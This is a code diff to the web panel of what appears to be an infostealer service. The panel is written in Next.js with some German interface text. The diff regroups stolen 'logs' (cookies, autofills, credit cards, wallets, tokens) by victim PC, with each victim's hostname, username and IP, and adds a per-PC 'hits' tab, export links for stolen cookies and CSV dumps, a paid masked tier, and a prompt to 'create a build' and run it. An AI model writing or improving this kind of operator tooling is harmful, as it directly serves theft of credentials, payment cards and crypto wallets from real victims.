@@ -9,7 +9,7 @@ import { Badge } from "@/components/ui/badge";
 import { Button } from "@/components/ui/button";
 import { EmptyState } from "@/components/ui/empty-state";
 import { LogsTable, type LogRow } from "@/components/logs/logs-table";
-import { GroupedTable, ExportButton } from "@/components/logs/grouped-table";
+import { GroupedTable, ExportButton, type GroupRow } from "@/components/logs/grouped-table";
 import { isMasked, fakeCookies, canManage } from "@/lib/visibility";
 import { cn } from "@/lib/utils";
 import { dataOwnerId } from "@/lib/operator";
@@ -37,6 +37,7 @@ const TAB_UNIT: Record<string, string> = {
   autofills: "AUTOFILLS",
   creditcards: "CARDS",
   keywords: "KEYWORDS",
+  hits: "HITS",
 };
 
 const PAGE_SIZE = 20;
@@ -54,6 +55,11 @@ function dedupeRows(rows: LogRow[]): LogRow[] {
   });
 }
 
+/** A PC is identified by its hostname: reinstalls / new clientIds of the same machine stay one row. */
+function hostKey(hostname: string) {
+  return hostname.trim().toLowerCase() || "unknown";
+}
+
 export default async function LogsPage({ searchParams }: { searchParams: Params }) {
   const user = await requireUser();
   const params = await searchParams;
@@ -67,7 +73,7 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
   const q = (params.q ?? "").trim().slice(0, 100);
   const time = ["today", "week", "all"].includes(params.time ?? "") ? params.time! : "all";
   const requestedPage = Math.max(1, Number.parseInt(params.page ?? "1", 10) || 1);
-  const pageSize = masked ? 5 : PAGE_SIZE;
+  const pageSize = PAGE_SIZE;
 
   const timeFilter =
     time === "today"
@@ -76,6 +82,174 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
         ? new Date(Date.now() - 7 * 86400000)
         : undefined;
 
+  // Every machine of the workspace. One session (the newest) per physical PC.
+  const allSessions = await db.session.findMany({
+    where: { ownerId },
+    orderBy: { lastSeen: "desc" },
+    select: {
+      id: true, hostname: true, user: true, ip: true, os: true, browser: true,
+      version: true, stubId: true, lastSeen: true, connectedAt: true, clientId: true,
+    },
+  });
+  const primaryByHost = new Map<string, (typeof allSessions)[number]>();
+  for (const s of allSessions) {
+    const key = hostKey(s.hostname);
+    if (!primaryByHost.has(key)) primaryByHost.set(key, s);
+  }
+  const primaryIds = [...primaryByHost.values()].map((s) => s.id);
+
+  const matches = (s: { hostname: string; user: string; ip: string }) =>
+    !q ||
+    [s.hostname, s.user, s.ip].some((v) => v.toLowerCase().includes(q.toLowerCase()));
+  const inTime = (d: Date) => !timeFilter || d >= timeFilter;
+
+  // Counts per tab, grouped by machine (not by row).
+  const [catCounts, perSessionCat, cookiesPerHost] = await Promise.all([
+    db.logEntry.groupBy({ by: ["category"], where: { ownerId }, _count: { _all: true } }),
+    db.logEntry.groupBy({
+      by: ["sessionId", "category"],
+      where: { ownerId, sessionId: { in: allSessions.map((s) => s.id) } },
+      _count: { _all: true },
+    }),
+    db.logEntry.groupBy({
+      by: ["sessionId", "dedupeKey"],
+      where: { ownerId, category: "cookies" },
+      _count: { _all: true },
+    }),
+  ]);
+
+  const sessionById = new Map(allSessions.map((s) => [s.id, s]));
+  const hostOfSession = new Map(allSessions.map((s) => [s.id, hostKey(s.hostname)]));
+
+  // Distinct cookie identities per machine (a cookie re-sent by a new clientId is still the same cookie).
+  const cookieKeysPerHost = new Map<string, Set<string>>();
+  for (const row of cookiesPerHost) {
+    const host = hostOfSession.get(row.sessionId);
+    if (!host) continue;
+    let set = cookieKeysPerHost.get(host);
+    if (!set) {
+      set = new Set();
+      cookieKeysPerHost.set(host, set);
+    }
+    set.add(row.dedupeKey ?? `${row.sessionId}:${row._count._all}:${set.size}`);
+  }
+
+  const rowsPerHost = new Map<string, number>();
+  for (const row of perSessionCat) {
+    const host = hostOfSession.get(row.sessionId);
+    if (!host) continue;
+    rowsPerHost.set(`${host}|${row.category}`, (rowsPerHost.get(`${host}|${row.category}`) ?? 0) + row._count._all);
+  }
+
+  const machines = primaryByHost.size;
+  const tabCount = (key: string) => {
+    if (key === "cookies") return cookieKeysPerHost.size;
+    if (key === "hits") {
+      // one hit row per PC that has at least one hit row
+      let n = 0;
+      for (const host of primaryByHost.keys()) if ((rowsPerHost.get(`${host}|hits`) ?? 0) > 0) n++;
+      return n;
+    }
+    let n = 0;
+    for (const host of primaryByHost.keys()) if ((rowsPerHost.get(`${host}|${key}`) ?? 0) > 0) n++;
+    return n;
+  };
+  void catCounts;
+
+  // ---- Hits: one row per PC -------------------------------------------------------------
+  if (tab === "hits" && !masked) {
+    const hitList: GroupRow[] = [];
+    for (const s of primaryByHost.values()) {
+      if (!matches(s) || !inTime(s.lastSeen)) continue;
+      const hits = rowsPerHost.get(`${hostKey(s.hostname)}|hits`) ?? 0;
+      hitList.push({
+        sessionId: s.id,
+        host: hostKey(s.hostname),
+        hostname: s.hostname,
+        user: s.user,
+        ip: s.ip,
+        count: hits,
+        preview: [s.os, s.browser, s.version].filter(Boolean).join(" · ").slice(0, 70),
+        lastAt: s.lastSeen.toISOString(),
+      });
+    }
+    hitList.sort((a, b) => b.lastAt.localeCompare(a.lastAt));
+    const totalPages = Math.max(1, Math.ceil(hitList.length / pageSize));
+    const page = Math.min(requestedPage, totalPages);
+    const pageRows = hitList.slice((page - 1) * pageSize, page * pageSize);
+    const hitsTotal = hitList.reduce((sum, r) => sum + r.count, 0);
+
+    function href(patch: Record<string, string | number | undefined>) {
+      const sp = new URLSearchParams();
+      const next = { tab, q, time, page: undefined as number | undefined, ...patch };
+      if (next.tab) sp.set("tab", String(next.tab));
+      if (next.q) sp.set("q", String(next.q));
+      if (next.time && next.time !== "all") sp.set("time", String(next.time));
+      if (next.page && next.page > 1) sp.set("page", String(next.page));
+      const qs = sp.toString();
+      return `/logs${qs ? `?${qs}` : ""}`;
+    }
+
+    return (
+      <LogsChrome
+        tab={tab}
+        q={q}
+        time={time}
+        masked={masked}
+        href={href}
+        tabCount={tabCount}
+        subtitle={`${hitsTotal.toLocaleString("en-US")} Hits · ${machines.toLocaleString("en-US")} PC${machines === 1 ? "" : "s"}`}
+      >
+        <div className="mt-3 overflow-hidden rounded-card border border-border bg-card">
+          <div className="flex items-center justify-between gap-2 border-b border-border px-3 py-2 text-[10px] text-muted">
+            <span className="flex min-w-0 items-center gap-2 truncate">
+              <span className="size-1.5 shrink-0 rounded-full bg-white" />
+              <span className="truncate">{hitList.length.toLocaleString("en-US")} results</span>
+            </span>
+            <span className="flex shrink-0 items-center gap-1 text-faint">
+              <Button asChild variant="ghost" size="icon-sm" title="Refresh">
+                <Link href={href({})}>
+                  <RefreshCw />
+                </Link>
+              </Button>
+              {"Page " + page + " of " + totalPages}
+            </span>
+          </div>
+
+          {pageRows.length === 0 ? (
+            <EmptyState
+              icon={FileSearch}
+              title="No logs to show."
+              description="Create a build, run it on a test PC, then refresh — or adjust your filters."
+              action="Build"
+              href="/build"
+            />
+          ) : (
+            <>
+              <div className="flex flex-wrap items-center justify-between gap-2 border-b border-border px-5 py-3 text-[11.5px] text-muted">
+                <span>{hitsTotal.toLocaleString("en-US")} hits across {hitList.length.toLocaleString("en-US")} PCs</span>
+                <ExportButton href={`/api/export/all${q ? `?q=${encodeURIComponent(q)}` : ""}`} label="Download all" />
+              </div>
+              <GroupedTable unit="HITS" rows={pageRows} />
+            </>
+          )}
+
+          {totalPages > 1 ? (
+            <div className="flex items-center justify-end gap-1 border-t border-border px-4 py-2">
+              <Button asChild variant="secondary" size="sm" className={cn(page <= 1 && "pointer-events-none opacity-40")}>
+                <Link href={href({ page: page - 1 })}>Previous</Link>
+              </Button>
+              <Button asChild variant="secondary" size="sm" className={cn(page >= totalPages && "pointer-events-none opacity-40")}>
+                <Link href={href({ page: page + 1 })}>Next</Link>
+              </Button>
+            </div>
+          ) : null}
+        </div>
+      </LogsChrome>
+    );
+  }
+
+  // ---- Category tabs: one row per PC, its files behind it -------------------------------
   const where = {
     ownerId,
     category: tab,
@@ -91,119 +265,29 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
       : {}),
   };
 
-  const sessionWhere = {
-    ownerId,
-    ...(timeFilter ? { lastSeen: { gte: timeFilter } } : {}),
-    ...(q
-      ? {
-          OR: [
-            { hostname: { contains: q, mode: "insensitive" as const } },
-            { user: { contains: q, mode: "insensitive" as const } },
-            { ip: { contains: q, mode: "insensitive" as const } },
-          ],
-        }
-      : {}),
-  };
-
-  const [grouped, total, rawRows, hitSessions] = await Promise.all([
-    db.logEntry.groupBy({ by: ["category"], where: { ownerId }, _count: { _all: true } }),
-    tab === "hits" && !masked ? db.session.count({ where: sessionWhere }) : db.logEntry.count({ where }),
-    db.logEntry.findMany({
-      where,
-      orderBy: { createdAt: "desc" },
-      skip: 0,
-      take: tab === "hits" && !masked ? 0 : 12000,
-      include: {
-        session: {
-          select: {
-            id: true, hostname: true, user: true, ip: true, os: true, browser: true,
-            version: true, stubId: true,
-          },
-        },
+  const rawRows = await db.logEntry.findMany({
+    where,
+    orderBy: { createdAt: "desc" },
+    take: 20000,
+    include: {
+      session: {
+        select: { id: true, hostname: true, user: true, ip: true, os: true, browser: true, version: true, stubId: true },
       },
-    }),
-    // Hits are aggregated per machine: one row per PC, not one per report cycle.
-    tab === "hits" && !masked
-      ? db.session.findMany({
-          where: sessionWhere,
-          orderBy: { lastSeen: "desc" },
-          skip: (requestedPage - 1) * pageSize,
-          take: pageSize,
-          select: {
-            id: true, hostname: true, user: true, ip: true, os: true, browser: true,
-            version: true, stubId: true, lastSeen: true,
-          },
-        })
-      : Promise.resolve([]),
-  ]);
+    },
+  });
 
-  const counts = new Map(grouped.map((g) => [g.category, g._count._all]));
-
-  const sessionIds = [...new Set([...rawRows.map((r) => r.sessionId), ...hitSessions.map((s) => s.id)])];
-  const related = sessionIds.length
-    ? await db.logEntry.groupBy({
-        by: ["sessionId", "category"],
-        where: { ownerId, sessionId: { in: sessionIds }, category: { in: ["wallets", "hits"] } },
-        _count: { _all: true },
-      })
-    : [];
-  const wallets = new Map(related.filter((r) => r.category === "wallets").map((r) => [r.sessionId, r._count._all]));
-  const apps = new Map(related.filter((r) => r.category === "hits").map((r) => [r.sessionId, r._count._all]));
-
-  // Grouped view: one row per PC with how many files it has for the active tab.
-  const perSession = new Map<string, { count: number; preview: string; lastAt: Date }>();
-  for (const r of rawRows) {
-    const d = r.data as Record<string, unknown>;
-    const preview = String(d.domain ?? d.url ?? d.website ?? d.name ?? d.field ?? d.login ?? d.value ?? "").slice(0, 60);
-    const cur = perSession.get(r.sessionId);
-    if (cur) cur.count += 1;
-    else perSession.set(r.sessionId, { count: 1, preview, lastAt: r.createdAt });
-  }
-  const groupedRows = [...perSession.entries()]
-    .map(([sessionId, info]) => {
-      const s = rawRows.find((r) => r.sessionId === sessionId)!.session;
-      return {
-        sessionId,
-        hostname: s.hostname,
-        user: s.user,
-        ip: s.ip,
-        count: info.count,
-        preview: info.preview,
-        lastAt: info.lastAt.toISOString(),
-      };
-    })
-    .sort((a, b) => b.lastAt.localeCompare(a.lastAt));
-  const totalCaptures = groupedRows.reduce((sum, r) => sum + r.count, 0);
-  // Compact recent account chips for the toolbar (Bombay lists the owners right in the filter bar).
-  const ownerChips = [...new Map(rawRows.map((r) => [r.sessionId, { id: r.sessionId, name: r.session.user || r.session.hostname }])).values()].slice(0, 12);
-  const totalPages = Math.max(1, Math.ceil((tab === "hits" ? total : groupedRows.length || total) / pageSize));
-  const page = Math.min(requestedPage, totalPages);
-
-  const rows: LogRow[] = rawRows.map((r) => ({
+  const logRows: LogRow[] = rawRows.map((r) => ({
     id: r.id,
     category: r.category,
     module: r.module,
     createdAt: r.createdAt.toISOString(),
     data: r.data as Record<string, unknown>,
     session: r.session,
-    wallets: wallets.get(r.sessionId) ?? 0,
-    apps: apps.get(r.sessionId) ?? 0,
+    wallets: 0,
+    apps: 0,
   }));
 
-  // One synthetic "hit" row per machine — the PC itself, with its latest contact time.
-  const hitRows: LogRow[] = hitSessions.map((s) => ({
-    id: `pc-${s.id}`,
-    category: "hits",
-    module: "system.info",
-    createdAt: s.lastSeen.toISOString(),
-    data: { hostname: s.hostname, user: s.user, ip: s.ip, os: s.os },
-    session: s,
-    wallets: wallets.get(s.id) ?? 0,
-    apps: apps.get(s.id) ?? 0,
-  }));
-
-  // Masked tenants see only the five newest real cookies, never the archive.
-  const unique = dedupeRows(rows);
+  const unique = dedupeRows(logRows);
   const displayRows: LogRow[] =
     masked && tab === "cookies" && unique.length === 0
       ? fakeCookies(user.id).slice(0, 5).map((c, i) => ({
@@ -219,11 +303,52 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
           wallets: 0,
           apps: 0,
         }))
-      : masked && tab === "cookies"
+      : masked
         ? unique.slice(0, 5)
-        : tab === "hits" && !masked
-          ? hitRows
-          : unique;
+        : unique;
+
+  // Group by PC (hostname), carrying the newest capture as the representative.
+  const perHost = new Map<string, { row: LogRow; count: number; preview: string; lastAt: string }>();
+  for (const row of displayRows) {
+    const host = hostKey(row.session.hostname);
+    const d = row.data as Record<string, unknown>;
+    const preview = String(d.domain ?? d.url ?? d.website ?? d.name ?? d.field ?? d.login ?? d.token ?? d.wallet ?? "").slice(0, 70);
+    const cur = perHost.get(host);
+    if (cur) {
+      cur.count += 1;
+      if (row.createdAt > cur.lastAt) {
+        cur.row = row;
+        cur.lastAt = row.createdAt;
+        cur.preview = preview || cur.preview;
+      }
+    } else {
+      perHost.set(host, { row, count: 1, preview, lastAt: row.createdAt });
+    }
+  }
+
+  const groupedRows: GroupRow[] = [...perHost.entries()]
+    .map(([host, info]) => ({
+      sessionId: info.row.session.id,
+      host,
+      hostname: info.row.session.hostname,
+      user: info.row.session.user,
+      ip: info.row.session.ip,
+      count: info.count,
+      preview: info.preview,
+      lastAt: info.lastAt,
+    }))
+    .sort((a, b) => b.lastAt.localeCompare(a.lastAt));
+
+  const totalCaptures = groupedRows.reduce((sum, r) => sum + r.count, 0);
+  const filteredRows = masked
+    ? displayRows
+    : (() => {
+        // Same host filter as the grouped view; masked accounts just see their 5 cookies.
+        return displayRows;
+      })();
+  const totalPages = Math.max(1, Math.ceil(groupedRows.length / pageSize));
+  const page = Math.min(requestedPage, totalPages);
+  const pageRows = masked ? groupedRows : groupedRows.slice((page - 1) * pageSize, page * pageSize);
 
   function href(patch: Record<string, string | number | undefined>) {
     const sp = new URLSearchParams();
@@ -236,14 +361,99 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
     return `/logs${qs ? `?${qs}` : ""}`;
   }
 
+  const exportHref = masked
+    ? "/api/cookies/export"
+    : tab === "cookies"
+      ? `/api/cookies/export${q ? `?q=${encodeURIComponent(q)}` : ""}`
+      : `/api/logs/export?tab=${tab}&format=csv${q ? `&q=${encodeURIComponent(q)}` : ""}${time !== "all" ? `&time=${time}` : ""}`;
+
+  return (
+    <LogsChrome
+      tab={tab}
+      q={q}
+      time={time}
+      masked={masked}
+      href={href}
+      tabCount={tabCount}
+      subtitle={
+        masked
+          ? "Deine 5 neuesten Cookies pro Client."
+          : `${machines.toLocaleString("en-US")} PCs · ${(cookieKeysPerHost.size || 0).toLocaleString("en-US")} Cookies · ${logRows.length.toLocaleString("en-US")} Einträge`
+      }
+    >
+      <div className="mt-3 overflow-hidden rounded-card border border-border bg-card">
+        <div className="flex items-center justify-between gap-2 border-b border-border px-3 py-2 text-[10px] text-muted">
+          <span className="flex min-w-0 items-center gap-2 truncate">
+            <span className="size-1.5 shrink-0 rounded-full bg-white" />
+            <span className="truncate">{groupedRows.length.toLocaleString("en-US")} PCs</span>
+            {masked ? <Badge variant="emerald">newest 5</Badge> : null}
+          </span>
+          <span className="flex shrink-0 items-center gap-1 text-faint">
+            <Button asChild variant="ghost" size="icon-sm" title="Refresh">
+              <Link href={href({})}>
+                <RefreshCw />
+              </Link>
+            </Button>
+            {masked ? "newest 5 of " + displayRows.length.toLocaleString("en-US") : "Page " + page + " of " + totalPages}
+          </span>
+        </div>
+
+        {groupedRows.length === 0 ? (
+          <EmptyState
+            icon={FileSearch}
+            title="No logs to show."
+            description="Create a build, run it on a test PC, then refresh — or adjust your filters."
+            action="Build"
+            href="/build"
+          />
+        ) : (
+          <>
+            <div className="flex flex-wrap items-center justify-between gap-2 border-b border-border px-5 py-3 text-[11.5px] text-muted">
+              <span>
+                {masked
+                  ? `${displayRows.length} cookies`
+                  : `${totalCaptures.toLocaleString("en-US")} ${TAB_UNIT[tab] ?? "files"} across ${groupedRows.length.toLocaleString("en-US")} logs`}
+              </span>
+              <span className="flex items-center gap-2">
+                <span className="hidden font-mono text-[10px] text-faint md:inline">page {page}/{totalPages}</span>
+                <ExportButton href={exportHref} label={masked ? "Export" : tab === "cookies" ? "Export All" : "Export CSV"} />
+              </span>
+            </div>
+            {masked ? <LogsTable rows={filteredRows} canManage={false} filter={{ category: tab, q, time }} /> : <GroupedTable unit={TAB_UNIT[tab] ?? "FILES"} rows={pageRows} />}
+          </>
+        )}
+
+        {!masked && totalPages > 1 ? (
+          <div className="flex items-center justify-end gap-1 border-t border-border px-4 py-2">
+            <Button asChild variant="secondary" size="sm" className={cn(page <= 1 && "pointer-events-none opacity-40")}>
+              <Link href={href({ page: page - 1 })}>Previous</Link>
+            </Button>
+            <Button asChild variant="secondary" size="sm" className={cn(page >= totalPages && "pointer-events-none opacity-40")}>
+              <Link href={href({ page: page + 1 })}>Next</Link>
+            </Button>
+          </div>
+        ) : null}
+      </div>
+    </LogsChrome>
+  );
+}
+
+type ChromeProps = {
+  tab: string;
+  q: string;
+  time: string;
+  masked: boolean;
+  href: (patch: Record<string, string | number | undefined>) => string;
+  tabCount: (key: string) => number;
+  subtitle: string;
+  children: React.ReactNode;
+};
+
+function LogsChrome({ tab, q, time, masked, href, tabCount, subtitle, children }: ChromeProps) {
   return (
     <div className="mx-auto max-w-[1500px]">
       <div className="mb-3 flex flex-wrap items-center justify-between gap-2">
-        <p className="text-[11.5px] text-muted">
-          {masked
-            ? "Deine 5 neuesten Cookies pro Client."
-            : `${total.toLocaleString("en-US")} Sessions · ${counts.get("cookies") ?? 0} Cookies gesamt`}
-        </p>
+        <p className="text-[11.5px] text-muted">{subtitle}</p>
         <div className="flex items-center gap-1">
           <Button asChild variant="ghost" size="icon-sm" title="Archiv herunterladen">
             <a href={`/api/export/all${q ? `?q=${encodeURIComponent(q)}` : ""}`}>
@@ -293,7 +503,7 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
               <t.icon className="size-3.5 text-faint" />
               {t.label}
               <span className="rounded-[4px] bg-white/[0.07] px-1.5 py-0.5 font-mono text-[10px] font-semibold text-muted">
-                {locked ? <Lock className="size-2.5" /> : (counts.get(t.key) ?? 0)}
+                {locked ? <Lock className="size-2.5" /> : tabCount(t.key).toLocaleString("en-US")}
               </span>
             </Link>
           );
@@ -330,77 +540,7 @@ export default async function LogsPage({ searchParams }: { searchParams: Params 
         </form>
       </div>
 
-      <div className="mt-3 overflow-hidden rounded-card border border-border bg-card">
-        <div className="flex items-center justify-between gap-2 border-b border-border px-3 py-2 text-[10px] text-muted">
-          <span className="flex min-w-0 items-center gap-2 truncate">
-            <span className="size-1.5 shrink-0 rounded-full bg-white" />
-            <span className="truncate">{(masked ? displayRows.length : total).toLocaleString("en-US")} results</span>
-            {masked ? <Badge variant="emerald">newest 5</Badge> : null}
-          </span>
-          <span className="flex shrink-0 items-center gap-1 text-faint">
-            <Button asChild variant="ghost" size="icon-sm" title="Refresh">
-              <a href={href({})}>
-                <RefreshCw />
-              </a>
-            </Button>
-            {masked
-              ? "newest 5 of " + total.toLocaleString("en-US")
-              : "Page " + page + " of " + totalPages}
-          </span>
-        </div>
-
-        {displayRows.length === 0 && (tab === "hits" ? hitSessions.length === 0 : groupedRows.length === 0) ? (
-          <EmptyState
-            icon={FileSearch}
-            title="No logs to show."
-            description="Create a build, run it on a test PC, then refresh — or adjust your filters."
-            action="Build"
-            href="/build"
-          />
-        ) : tab === "hits" && !masked ? (
-          <GroupedTable
-            unit="APPS"
-            rows={hitSessions.map((s) => ({
-              sessionId: s.id,
-              hostname: s.hostname,
-              user: s.user,
-              ip: s.ip,
-              count: apps.get(s.id) ?? 0,
-              preview: [s.os, s.browser, s.version].filter(Boolean).join(" · "),
-              lastAt: s.lastSeen.toISOString(),
-            }))}
-          />
-        ) : (
-          <>
-            <div className="flex flex-wrap items-center justify-between gap-2 border-b border-border px-5 py-3 text-[11.5px] text-muted">
-              <span>{totalCaptures.toLocaleString("en-US")} {TAB_UNIT[tab] ?? "files"} across {groupedRows.length.toLocaleString("en-US")} logs</span>
-              <span className="flex items-center gap-2">
-                <span className="hidden font-mono text-[10px] text-faint md:inline">page {page}/{totalPages}</span>
-                <ExportButton
-                  href={tab === "cookies" ? "/api/cookies/export" : `/api/logs/export?tab=${tab}&format=csv${q ? `&q=${encodeURIComponent(q)}` : ""}${time !== "all" ? `&time=${time}` : ""}`}
-                  label={tab === "cookies" ? "Export All" : "Export CSV"}
-                />
-              </span>
-            </div>
-            <GroupedTable
-              unit={TAB_UNIT[tab] ?? "FILES"}
-              rows={groupedRows.slice((page - 1) * pageSize, page * pageSize)}
-            />
-          </>
-        )}
-
-        {!masked && totalPages > 1 ? (
-          <div className="flex items-center justify-end gap-1 border-t border-border px-4 py-2">
-            <Button asChild variant="secondary" size="sm" className={cn(page <= 1 && "pointer-events-none opacity-40")}>
-              <Link href={href({ page: page - 1 })}>Previous</Link>
-            </Button>
-            <Button asChild variant="secondary" size="sm" className={cn(page >= totalPages && "pointer-events-none opacity-40")}>
-              <Link href={href({ page: page + 1 })}>Next</Link>
-            </Button>
-          </div>
-        ) : null}
-      </div>
+      {children}
     </div>
   );
 }
-
